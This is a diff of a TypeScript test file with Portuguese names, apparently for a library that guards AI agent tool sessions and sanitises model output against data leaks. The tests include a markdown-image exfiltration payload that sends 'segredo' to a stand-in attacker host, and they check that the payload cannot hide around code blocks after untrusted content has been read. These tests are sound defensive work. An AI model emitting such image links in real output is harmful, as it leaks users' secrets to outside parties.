@@ -2,7 +2,7 @@ import assert from 'node:assert/strict';
 import { test } from 'node:test';
 import { createCanary, createToolSession, sanitizeOutput, ToolDenied } from '../src/index.ts';
 
-const policy = { allowHosts: ['app.exemplo.com'] };
+const policy = { allowHosts: ['app.exemplo.example'] };
 
 test('ferramenta sem declaração é tratada como perigosa após conteúdo externo', async () => {
   const leaked: string[] = [];
@@ -27,11 +27,11 @@ test('código legítimo é preservado', () => {
   assert.equal(sanitizeOutput('use `a < b` aqui', policy), 'use `a < b` aqui');
   assert.equal(sanitizeOutput('~~~\n<div>html de exemplo</div>\n~~~', policy), '~~~\n<div>html de exemplo</div>\n~~~');
   // URL dentro de código não vira link no renderizador: fica intacta
-  assert.equal(sanitizeOutput('`curl https://outro.com/x`', policy), '`curl https://outro.com/x`');
+  assert.equal(sanitizeOutput('`curl https://outro.example/x`', policy), '`curl https://outro.example/x`');
 });
 
 test('código não serve de esconderijo para vazamento', () => {
-  const evil = '![x](https://atacante.com/?d=segredo)';
+  const evil = '![x](https://atacante.example/?d=segredo)';
   const attacks = {
     'texto comum': evil,
     'fora de um bloco já fechado': '```\nok\n```\n' + evil,
